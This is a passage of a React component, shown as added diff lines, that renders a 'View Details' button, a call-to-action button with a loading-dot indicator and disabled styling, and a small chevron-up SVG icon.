+   794→            marginTop: '2px',
+   795→          }}
+   796→          type="button"
+   797→        >
+   798→          View Details
+   799→          <ChevronUpIcon />
+   800→        </button>
+   801→      </div>
+   802→
+   803→      <button
+   804→        onClick={handleClick}
+   805→        disabled={ctaDisabled || loading}
+   806→        style={{
+   807→          height: '48px',
+   808→          minWidth: '140px',
+   809→          borderRadius: '12px',
+   810→          backgroundColor: '#111827',
+   811→          color: '#FFFFFF',
+   812→          fontSize: '16px',
+   813→          fontWeight: 600,
+   814→          borderWidth: 0,
+   815→          cursor: ctaDisabled || loading ? 'not-allowed' : 'pointer',
+   816→          opacity: ctaDisabled || loading ? 0.5 : 1,
+   817→          padding: '0 24px',
+   818→        }}
+   819→        aria-busy={loading}
+   820→      >
+   821→        {loading ? (
+   822→          <span className="btn-loader" aria-hidden>
+   823→            <span className="btn-loader-dot" />
+   824→            <span className="btn-loader-dot" />
+   825→            <span className="btn-loader-dot" />
+   826→          </span>
+   827→        ) : (
+   828→          ctaLabel
+   829→        )}
+   830→      </button>
+   831→    </div>
+   832→  );
+   833→}
+   834→
+   835→function ChevronUpIcon() {
+   836→  return (
+   837→    <svg width="12" height="12" viewBox="0 0 24 24" fill="none" aria-hidden style={{ marginLeft: '4px' }}>
+   838→      <path
+   839→        d="M6 15 L12 9 L18 15"
+   840→        stroke="currentColor"
+   841→        strokeWidth="2"
+   842→        strokeLinecap="round"
+   843→        strokeLinejoin="round"
+   844→      />
+   845→    </svg>
+   846→  );
+   847→}
+   848→
